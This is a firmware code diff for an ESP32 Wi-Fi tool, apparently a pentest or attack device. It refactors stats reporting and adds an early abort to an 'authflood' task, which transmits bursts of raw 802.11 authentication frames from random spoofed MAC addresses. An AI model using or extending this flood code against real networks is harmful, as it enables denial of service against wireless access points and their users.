@@ -94,6 +94,17 @@ static void stats_flush(uint32_t *ok, uint32_t *fail, int8_t *last_err)
     portEXIT_CRITICAL(&s_lock);
 }
 
+static void stats_print(void)
+{
+    uint32_t sent_total, failed_total;
+    portENTER_CRITICAL(&s_lock);
+    sent_total = s_st.sent;
+    failed_total = s_st.failed;
+    portEXIT_CRITICAL(&s_lock);
+    printf("EVT:authflood.stat:{\"sent\":%lu,\"failed\":%lu}\n",
+           (unsigned long)sent_total, (unsigned long)failed_total);
+}
+
 static void authflood_task(void *arg)
 {
     (void)arg;
@@ -123,8 +134,12 @@ static void authflood_task(void *arg)
     uint32_t ok = 0, fail = 0;
     int8_t last_err = 0;
     bool logged_err = false;
+    bool any_ok = false;
+    int zero_rounds = 0;
+    esp_err_t fatal_err = ESP_OK;
 
     while (!s_cancel && band_ok && (end_us == 0 || esp_timer_get_time() < end_us)) {
+        int round_ok = 0;
         for (int i = 0; i < burst; i++) {
             /* 每帧新的随机客户端 MAC（本地管理位 = 1，单播位 = 0） */
             esp_fill_random(sa, 6);
@@ -133,6 +148,8 @@ static void authflood_task(void *arg)
             err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), true);
             if (err == ESP_OK) {
                 ok++;
+                round_ok++;
+                any_ok = true;
             } else {
                 fail++;
                 last_err = (int8_t)err;
@@ -142,17 +159,24 @@ static void authflood_task(void *arg)
                 }
             }
         }
+        /*
+         * 快速失败：ESP32-C5 官方 libnet80211 不接受 Open System Auth 子类型 0xB0，
+         * 每帧返回 ESP_ERR_INVALID_ARG 并在驱动里打印 "unsupport frame type: 0b0"。
+         * 从未成功过且整轮失败时中止，避免整个时长内持续刷日志。其他错误连续两轮才判死。
+         */
+        if (round_ok == 0 && !any_ok) {
+            if (err == ESP_ERR_INVALID_ARG || ++zero_rounds >= 2) {
+                fatal_err = err;
+                break;
+            }
+        } else {
+            zero_rounds = 0;
+        }
         int64_t now = esp_timer_get_time();
         if (now >= next_stat_us) {
             stats_flush(&ok, &fail, &last_err);
-            uint32_t sent_total, failed_total;
-            portENTER_CRITICAL(&s_lock);
-            sent_total = s_st.sent;
-            failed_total = s_st.failed;
-            portEXIT_CRITICAL(&s_lock);
             next_stat_us = now + 1000000LL;
-            printf("EVT:authflood.stat:{\"sent\":%lu,\"failed\":%lu}\n",
-                   (unsigned long)sent_total, (unsigned long)failed_total);
+            stats_print();
         }
         now = esp_timer_get_time();
         next_tx_us += interval_us;
@@ -168,6 +192,12 @@ static void authflood_task(void *arg)
     (void)radio_core_restore_default_ap();
 
     stats_flush(&ok, &fail, &last_err);
+    if (fatal_err != ESP_OK) {
+        ESP_LOGE(TAG, "raw Auth TX rejected by driver (%s) - aborting instead of retry storm",
+                 esp_err_to_name(fatal_err));
+        printf("EVT:authflood.unsupported:{\"err\":\"%s\"}\n", esp_err_to_name(fatal_err));
+    }
+    stats_print();
     bool cancelled = s_cancel;
     /* 先清本任务的退出状态，再释放 busy；旧任务不再在释放 busy 后写共享变量（防 stop/start 竞争） */
     portENTER_CRITICAL(&s_lock);
